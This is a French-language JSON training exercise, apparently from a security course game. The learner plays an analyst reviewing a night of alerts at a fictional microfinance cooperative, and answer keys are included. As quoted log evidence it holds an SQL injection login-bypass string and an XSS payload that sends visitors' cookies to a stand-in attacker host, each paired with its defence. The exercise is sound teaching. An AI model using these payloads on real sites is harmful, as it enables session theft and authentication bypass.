@@ -1,0 +1,196 @@
+{
+  "id": "reponse-incident-reseau-securise",
+  "order": 9,
+  "title": "Réponse à incident : la nuit agitée de la coopérative FinAgro",
+  "ticket": "CRY-1009",
+  "priority": "Critique",
+  "client": "FinAgro (coopérative de microfinance)",
+  "minutes": 35,
+  "level": "Avancé",
+  "chapters": [
+    "9-1-vpn-ipsec",
+    "9-2-wifi-wpa3",
+    "9-3-https-bases-donnees",
+    "9-4-attaques-defenses"
+  ],
+  "teaser": "Plusieurs alertes en une seule nuit : un scan suspect, une tentative d'injection, et un point d'accès Wi-Fi d'un autre temps.",
+  "dialogue": [
+    "{user}, FinAgro a eu une nuit agitée : plusieurs alertes de sécurité sont tombées en même temps, et leur équipe technique est débordée.",
+    "Je t'envoie le dossier complet : un relevé de scan réseau, une ligne de journal suspecte, et une question sur leur Wi-Fi qui traîne depuis des mois.",
+    "Analyse chaque élément, identifie le type d'attaque ou de faiblesse, et propose une défense concrète pour chacun.",
+    "C'est une synthèse de tout le chapitre sur la sécurisation des réseaux : prends ton temps."
+  ],
+  "outro": "Chaque alerte est analysée, chaque recommandation posée noir sur blanc. FinAgro corrige son Wi-Fi, ferme la faille applicative, et documente l'incident.",
+  "context": [
+    "FinAgro est une coopérative de microfinance qui opère une application web et un réseau Wi-Fi interne. Une nuit, plusieurs alertes de sécurité remontent en même temps.",
+    "Tu dois jouer le rôle d'analyste de première ligne : lire un relevé de scan réseau, reconnaître des types d'attaques à partir d'indices, et recommander les bonnes défenses réseau."
+  ],
+  "objectives": [
+    "Lire un relevé de scan réseau et comprendre les états des ports",
+    "Reconnaître une injection SQL et une attaque XSS à partir d'un indice",
+    "Comparer la sécurité WEP, WPA2 et WPA3",
+    "Distinguer les modes AH et ESP d'IPsec",
+    "Expliquer la différence entre un pare-feu périmétrique et une architecture Zero Trust"
+  ],
+  "reference": [
+    {
+      "title": "États de port (nmap)",
+      "sql": "open : un service répond. closed : le port est joignable mais rien n'écoute (RST reçu). filtered : aucune réponse, un pare-feu bloque silencieusement le paquet."
+    },
+    {
+      "title": "IPsec",
+      "sql": "AH (Authentication Header) : authentifie et vérifie l'intégrité, mais ne chiffre pas. ESP (Encapsulating Security Payload) : chiffre ET authentifie le contenu."
+    }
+  ],
+  "steps": [
+    {
+      "id": "s1",
+      "kind": "fields",
+      "title": "Lire le relevé de scan",
+      "task": "Voici un extrait du scan réalisé par l'attaquant contre un serveur de FinAgro (retrouvé dans les journaux du pare-feu). Identifie le port qui représente le plus grand risque historique, et pourquoi.",
+      "artifact": [
+        {
+          "kind": "table",
+          "title": "Résultat du scan (journal du pare-feu)",
+          "columns": [
+            "Port",
+            "État",
+            "Service présumé"
+          ],
+          "rows": [
+            [
+              "22",
+              "filtered",
+              "SSH"
+            ],
+            [
+              "23",
+              "open",
+              "Telnet"
+            ],
+            [
+              "443",
+              "open",
+              "HTTPS"
+            ],
+            [
+              "3306",
+              "filtered",
+              "MySQL"
+            ]
+          ]
+        }
+      ],
+      "fields": [
+        {
+          "id": "port",
+          "label": "Numéro du port le plus préoccupant à voir **ouvert**",
+          "answer": 23
+        },
+        {
+          "id": "raison",
+          "label": "Pourquoi ce port est un risque (un mot)",
+          "answer": "telnet",
+          "accept": [
+            "clair",
+            "non chiffré"
+          ]
+        }
+      ],
+      "solution": "Le port 23 (Telnet) est ouvert : Telnet transmet tout en clair, y compris les identifiants. C'est le service le plus risqué de la liste, bien plus que les ports filtrés (bloqués par le pare-feu, donc non exploitables depuis l'extérieur).",
+      "explain": "« filtered » signifie qu'un pare-feu bloque silencieusement les paquets vers ce port : c'est une bonne nouvelle pour SSH (22) et MySQL (3306), qui ne devraient de toute façon jamais être exposés directement sur Internet. Mais Telnet ouvert est une faille active, exploitable immédiatement par n'importe qui l'atteignant."
+    },
+    {
+      "id": "s2",
+      "kind": "choice",
+      "title": "Une ligne de journal suspecte",
+      "task": "Le journal applicatif de FinAgro montre cette requête, envoyée dans le champ « identifiant » d'un formulaire de connexion : `' OR '1'='1' --`. De quelle attaque s'agit-il ?",
+      "options": [
+        "Une injection SQL : l'attaquant tente de modifier la requête SQL exécutée par l'application pour contourner l'authentification",
+        "Une attaque par déni de service (DoS)",
+        "Une usurpation ARP (ARP spoofing)",
+        "Une rétrogradation de protocole (downgrade)"
+      ],
+      "answer": 0,
+      "explain": "Si l'application concatène directement l'entrée utilisateur dans une requête SQL, `' OR '1'='1' --` transforme la clause de vérification du mot de passe en une condition toujours vraie, et commente le reste de la requête. La parade : requêtes préparées (paramétrées), jamais de concaténation directe."
+    },
+    {
+      "id": "s3",
+      "kind": "choice",
+      "title": "Un autre indice, dans un champ commentaire",
+      "task": "Un client a signalé qu'un champ « commentaire » du site public de FinAgro contenait ceci : `<script>document.location='http://attaquant.exemple/vol?c='+document.cookie</script>`. Quelle attaque est en cours ?",
+      "options": [
+        "Une attaque XSS (Cross-Site Scripting) : un script malveillant est injecté et exécuté dans le navigateur des autres visiteurs, ici pour voler leurs cookies de session",
+        "Une attaque par force brute sur le mot de passe",
+        "Une attaque de l'homme du milieu (MITM) sur le Wi-Fi",
+        "Une attaque par rejeu (replay)"
+      ],
+      "answer": 0,
+      "explain": "Si le site affiche ce commentaire sans l'échapper, le script s'exécute dans le navigateur de chaque visiteur de la page, avec leurs propres cookies de session — ce qui peut permettre à l'attaquant de usurper leur session. La parade : échapper systématiquement toute donnée utilisateur affichée (encodage HTML), et une politique de sécurité de contenu (CSP)."
+    },
+    {
+      "id": "s4",
+      "kind": "choice",
+      "title": "Le Wi-Fi qui traîne depuis des mois",
+      "task": "Le point d'accès Wi-Fi des bureaux de FinAgro utilise encore **WEP**. Pourquoi faut-il le remplacer en urgence par **WPA3**, plutôt que de se contenter de WPA2 ?",
+      "options": [
+        "WEP est cassable en quelques minutes (clé RC4 et vecteurs d'initialisation trop courts) ; WPA3 ajoute en plus, par rapport à WPA2, une protection contre les attaques par dictionnaire hors ligne grâce à l'échange SAE",
+        "WEP et WPA2 sont identiques, seul le nom change",
+        "WPA3 ne fonctionne qu'avec des câbles Ethernet, pas en Wi-Fi",
+        "Aucune différence pratique entre WEP, WPA2 et WPA3"
+      ],
+      "answer": 0,
+      "explain": "WEP est cassé depuis le début des années 2000. WPA2 reste globalement solide (hors faille KRACK, corrigée), mais son échange de clé (4-way handshake) reste vulnérable à une attaque par dictionnaire hors ligne si le mot de passe est faible. WPA3 remplace cet échange par SAE (Simultaneous Authentication of Equals), résistant à ce type d'attaque même avec un mot de passe modeste."
+    },
+    {
+      "id": "s5",
+      "kind": "fields",
+      "title": "IPsec : AH ou ESP ?",
+      "task": "FinAgro veut relier son siège et son agence par un tunnel IPsec, avec confidentialité **et** authentification des données. Quel mode choisir ?",
+      "fields": [
+        {
+          "id": "mode",
+          "label": "Mode IPsec à utiliser",
+          "answer": "ESP"
+        }
+      ],
+      "solution": "ESP (Encapsulating Security Payload) chiffre ET authentifie les données. AH (Authentication Header) authentifie seulement, sans chiffrer : insuffisant ici, puisque la confidentialité est exigée.",
+      "explain": "AH est rarement utilisé seul aujourd'hui, notamment parce qu'il est incompatible avec le NAT (il authentifie jusqu'aux en-têtes IP, que le NAT modifie). ESP est le choix pratique quasi systématique pour un VPN IPsec moderne."
+    },
+    {
+      "id": "s6",
+      "kind": "choice",
+      "title": "Pare-feu périmétrique ou Zero Trust ?",
+      "task": "Après cet incident, FinAgro envisage une architecture **Zero Trust**. En quoi diffère-t-elle d'un pare-feu périmétrique classique ?",
+      "options": [
+        "Zero Trust ne fait confiance à aucune machine par défaut, même à l'intérieur du réseau interne : chaque accès est authentifié et autorisé individuellement, alors qu'un pare-feu périmétrique protège la frontière mais fait confiance à tout ce qui est « dedans »",
+        "Zero Trust supprime le besoin de tout mot de passe",
+        "Zero Trust s'applique uniquement aux réseaux Wi-Fi",
+        "Un pare-feu périmétrique est toujours suffisant, Zero Trust n'apporte rien de plus"
+      ],
+      "answer": 0,
+      "explain": "Un pare-feu périmétrique classique suppose qu'une fois à l'intérieur du réseau, une machine est de confiance — ce qui est précisément ce qu'exploite un attaquant qui a réussi à entrer (comme dans cet incident). Zero Trust vérifie chaque accès, quel que soit son origine, interne ou externe."
+    },
+    {
+      "id": "s7",
+      "kind": "choice",
+      "title": "Prioriser la suite",
+      "task": "FinAgro ne peut tout corriger en une seule nuit. Quelle action faut-il traiter en **priorité absolue** ?",
+      "options": [
+        "Fermer Telnet et corriger l'injection SQL (faille activement exploitable, exposée directement), avant de planifier le remplacement du Wi-Fi et la mise en place de Zero Trust",
+        "Remplacer tout de suite le Wi-Fi, le reste peut attendre",
+        "Rédiger d'abord un rapport d'incident complet avant toute action corrective",
+        "Aucune priorisation n'est nécessaire, tout doit être fait simultanément"
+      ],
+      "answer": 0,
+      "explain": "En réponse à incident, on traite d'abord ce qui est activement exploitable et exposé (Telnet ouvert, injection SQL confirmée) avant les faiblesses latentes (Wi-Fi interne, architecture à moyen terme). La documentation de l'incident se fait en parallèle, jamais au prix de retarder le confinement d'une faille active."
+    }
+  ],
+  "debrief": [
+    "« filtered » (bloqué par un pare-feu) n'est pas « sûr » en soi, mais « open » sur un service en clair comme Telnet est une urgence immédiate.",
+    "L'injection SQL exploite une concaténation non protégée ; la XSS exploite un affichage non échappé des données utilisateur. Les deux se corrigent à la source (requêtes préparées, échappement systématique).",
+    "WPA3 (SAE) protège contre les attaques par dictionnaire hors ligne, là où WPA2 reste exposé avec un mot de passe faible ; WEP est cassé depuis longtemps.",
+    "ESP chiffre et authentifie (le choix pratique pour un VPN IPsec) ; AH authentifie seul, sans chiffrer.",
+    "Zero Trust ne fait confiance à rien par défaut, même en interne — contrairement à un pare-feu périmétrique classique."
+  ]
+}
